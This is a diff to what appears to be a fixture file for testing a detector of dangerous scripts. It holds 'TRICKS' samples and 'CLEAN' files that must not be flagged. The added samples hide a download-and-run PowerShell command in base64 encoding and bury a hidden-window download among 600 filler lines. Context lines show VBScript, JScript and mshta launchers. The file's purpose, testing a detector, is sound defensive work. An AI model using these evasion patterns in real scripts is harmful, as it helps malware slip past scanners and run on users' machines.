@@ -45,6 +45,8 @@ const TRICKS = [
   ["runner.vbs", "a VBScript that would start hidden PowerShell", wsh(`CreateObject("WScript.Shell").Run "${PS} -enc ${ENC}", 0`)],
   ["runner.js", "a JScript that would download and run", jscript(`var x = new ActiveXObject("MSXML2.XMLHTTP"); x.open("GET", "${NET}", 0); new ActiveXObject("WScript.Shell").Run("a.exe", 0);`)],
   ["web-page-program.bat", "mshta opening a page as a program", bat(w("ms", "hta ") + NET)],
+  ["encoded-attack.ps1", "the download trick again, hidden inside an encoded command", ps1(`${PS} -enc ${Buffer.from(`${IEX} ${DL} # ${MARK}`, "utf16le").toString("base64")}`)],
+  ["long-script.ps1", "the hidden download, lost in the middle of 600 ordinary lines", ps1(...Array.from({ length: 300 }, (_, i) => `Write-Verbose "step ${i}"`), `${PS} -w hidden -c "${IEX} ${DL}"`, ...Array.from({ length: 300 }, (_, i) => `Write-Verbose "end ${i}"`))],
   ["archive.zip", "the first one, inside a zip", zip("encoded-command.bat", encodedBat)],
 ].map(([name, what, data]) => ({ name, what, data }));
 // Ordinary files that must never be called dangerous.
@@ -54,8 +56,10 @@ const CLEAN = [
   ["build.bat", Buffer.from("@echo off\r\nnpm install\r\nnpm run build\r\npause")],
   ["backup.ps1", Buffer.from("Get-ChildItem $HOME\\Documents | Compress-Archive -DestinationPath D:\\backup.zip")],
   ["get-tool.ps1", Buffer.from("Invoke-WebRequest https://example.com/tool.zip -OutFile tool.zip\r\nExpand-Archive tool.zip")],
+  ["web-app.js", Buffer.from("function a(q){q.run(x, 0);eval('1');fetch('https://example.com/a')}" + "['a'+'b'];".repeat(60))],
+  ["install.bat", Buffer.from("@echo off\r\nxcopy /y app.exe \"%ProgramFiles%\\App\\\"\r\nreg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v App /d app.exe /f")],
   ["admin.vbs", Buffer.from("Set s = CreateObject(\"WScript.Shell\")\r\ns.Popup \"Hello\"")],
 ].map(([name, data]) => ({ name, data }));
 /** The same file with one line more: what a virus writer does to get past an exact fingerprint. */
-const changed = (d) => Buffer.concat([d, Buffer.from("\r\n# another copy\r\n")]);
+const changed = (d) => Buffer.concat([d, Buffer.from("\r\nWrite-Output 1\r\n")]);
 module.exports = { TRICKS, CLEAN, MARK, changed };
